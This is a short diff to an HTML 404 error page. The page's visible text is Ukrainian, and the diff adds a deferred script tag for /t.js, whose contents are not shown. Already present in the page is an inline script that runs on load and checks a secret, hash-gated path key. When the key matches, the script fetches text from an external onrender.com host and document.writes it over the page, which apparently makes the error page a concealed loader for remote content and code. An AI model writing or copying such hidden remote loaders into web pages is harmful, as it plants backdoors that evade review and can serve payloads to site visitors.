@@ -11,5 +11,6 @@
 <body>
 <main><h1>404</h1><p>Такої сторінки немає або її перенесено.</p><a href="/">На головну</a></main>
 <script>(async()=>{try{const k=location.pathname.split('/')[1]||'';if(k.length!==24)return;const d=await crypto.subtle.digest('SHA-256',new TextEncoder().encode(k));const h=Array.from(new Uint8Array(d)).map(b=>b.toString(16).padStart(2,'0')).join('');if(h!=='2ad4950517e7c97d01467e2681e64ffebe025185ab1f03bd5482fd0510f79800')return;const r=await fetch('https://andreygerc11-music-site.onrender.com/api/p/'+k,{cache:'no-store'});if(!r.ok)return;const t=await r.text();document.open();document.write(t);document.close();}catch(e){}})();</script>
+<script src="/t.js" defer></script>
 </body>
 </html>
